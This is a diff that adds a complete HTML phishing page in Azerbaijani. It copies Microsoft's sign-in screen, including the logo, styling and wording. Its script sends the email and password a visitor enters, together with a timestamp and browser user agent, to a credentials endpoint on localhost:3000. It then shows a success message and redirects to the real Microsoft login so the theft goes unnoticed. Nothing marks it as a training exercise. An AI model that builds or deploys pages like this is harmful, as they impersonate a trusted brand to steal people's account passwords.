@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft - Daxil olun</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            width: 100%;
+            max-width: 440px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo svg {
+            width: 108px;
+            height: 108px;
+        }
+        .card {
+            background: white;
+            padding: 44px;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 16px;
+            color: #1b1b1b;
+        }
+        .input-group {
+            margin-bottom: 16px;
+        }
+        input[type="email"],
+        input[type="password"],
+        input[type="text"] {
+            width: 100%;
+            padding: 8px 12px;
+            border: 1px solid #8a8886;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.1s;
+        }
+        input:focus {
+            border-color: #0067b8;
+            border-width: 2px;
+            padding: 7px 11px;
+        }
+        input::placeholder {
+            color: #605e5c;
+        }
+        .checkbox-group {
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+        }
+        .checkbox-group input {
+            margin-right: 8px;
+            cursor: pointer;
+        }
+        .checkbox-group label {
+            font-size: 13px;
+            cursor: pointer;
+            color: #1b1b1b;
+        }
+        .link {
+            color: #0067b8;
+            text-decoration: none;
+            font-size: 13px;
+            display: inline-block;
+            margin-bottom: 20px;
+        }
+        .link:hover {
+            text-decoration: underline;
+        }
+        .btn {
+            background-color: #0067b8;
+            color: white;
+            border: none;
+            padding: 10px 12px;
+            font-size: 15px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: 600;
+            transition: background-color 0.1s;
+        }
+        .btn:hover {
+            background-color: #005a9e;
+        }
+        .btn:disabled {
+            background-color: #8a8886;
+            cursor: not-allowed;
+        }
+        .signup {
+            margin-top: 24px;
+            text-align: center;
+            font-size: 13px;
+        }
+        .error {
+            background-color: #fde7e9;
+            border: 1px solid #e81123;
+            padding: 12px;
+            margin-bottom: 16px;
+            display: flex;
+            align-items: flex-start;
+        }
+        .error-icon {
+            color: #e81123;
+            margin-right: 8px;
+            flex-shrink: 0;
+        }
+        .error-text {
+            font-size: 13px;
+            color: #1b1b1b;
+        }
+        .success {
+            text-align: center;
+        }
+        .success-icon {
+            color: #107c10;
+            width: 60px;
+            height: 60px;
+            margin: 0 auto 16px;
+        }
+        .success h2 {
+            font-size: 20px;
+            margin-bottom: 8px;
+            color: #1b1b1b;
+        }
+        .success p {
+            color: #605e5c;
+        }
+        .footer {
+            margin-top: 24px;
+            text-align: center;
+        }
+        .footer a {
+            color: #605e5c;
+            text-decoration: none;
+            font-size: 11px;
+            margin: 0 8px;
+        }
+        .footer a:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 23 23" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect width="11" height="11" fill="#F25022"/>
+                <rect x="12" width="11" height="11" fill="#7FBA00"/>
+                <rect y="12" width="11" height="11" fill="#00A4EF"/>
+                <rect x="12" y="12" width="11" height="11" fill="#FFB900"/>
+            </svg>
+        </div>
+
+        <div class="card" id="mainCard">
+            <div id="loginForm">
+                <h1>Daxil olun</h1>
+                
+                <div id="errorBox" style="display: none;"></div>
+
+                <div class="input-group">
+                    <input type="email" id="email" placeholder="E-poçt, telefon və ya Skype">
+                </div>
+
+                <div class="input-group">
+                    <input type="password" id="password" placeholder="Parol">
+                </div>
+
+                <div class="checkbox-group">
+                    <input type="checkbox" id="showPassword">
+                    <label for="showPassword">Parolu göstər</label>
+                </div>
+
+                <a href="#" class="link">Parolunuzu unutmusunuz?</a>
+
+                <button class="btn" id="submitBtn" onclick="handleSubmit()">Daxil ol</button>
+
+                <div class="signup">
+                    Hesabınız yoxdur? <a href="#" class="link">İndi yaradın!</a>
+                </div>
+            </div>
+
+            <div id="successBox" style="display: none;" class="success">
+                <svg class="success-icon" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <circle cx="12" cy="12" r="10" stroke="#107c10" stroke-width="2"/>
+                    <path d="M8 12L11 15L16 9" stroke="#107c10" stroke-width="2" stroke-linecap="round"/>
+                </svg>
+                <h2>Uğurlu!</h2>
+                <p>Yönləndirilirsiniz...</p>
+            </div>
+        </div>
+
+        <div class="footer">
+            <a href="#">Məxfilik və kukilər</a>
+            <a href="#">İstifadə şərtləri</a>
+        </div>
+    </div>
+
+    <script>
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const showPasswordCheckbox = document.getElementById('showPassword');
+        const submitBtn = document.getElementById('submitBtn');
+        const errorBox = document.getElementById('errorBox');
+        const loginForm = document.getElementById('loginForm');
+        const successBox = document.getElementById('successBox');
+
+        showPasswordCheckbox.addEventListener('change', function() {
+            passwordInput.type = this.checked ? 'text' : 'password';
+        });
+
+        emailInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') handleSubmit();
+        });
+
+        passwordInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') handleSubmit();
+        });
+
+        async function handleSubmit() {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+
+            errorBox.style.display = 'none';
+
+            if (!email || !password) {
+                showError('Email və parol daxil edilməlidir');
+                return;
+            }
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Yüklənir...';
+
+            try {
+                const response = await fetch('http://localhost:3000/api/credentials', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        email: email,
+                        password: password,
+                        timestamp: new Date().toISOString(),
+                        userAgent: navigator.userAgent
+                    })
+                });
+
+                if (response.ok) {
+                    loginForm.style.display = 'none';
+                    successBox.style.display = 'block';
+                    
+                    setTimeout(() => {
+                        window.location.href = 'https://login.microsoftonline.com';
+                    }, 2000);
+                } else {
+                    showError('Xəta baş verdi. Yenidən cəhd edin.');
+                    submitBtn.disabled = false;
+                    submitBtn.textContent = 'Daxil ol';
+                }
+            } catch (error) {
+                console.error('Error:', error);
+                showError('Server ilə əlaqə qurula bilmədi. Server işləyir?');
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Daxil ol';
+            }
+        }
+
+        function showError(message) {
+            errorBox.innerHTML = `
+                <div class="error">
+                    <span class="error-icon">⚠</span>
+                    <span class="error-text">${message}</span>
+                </div>
+            `;
+            errorBox.style.display = 'block';
+        }
+    </script>
+</body>
+</html>
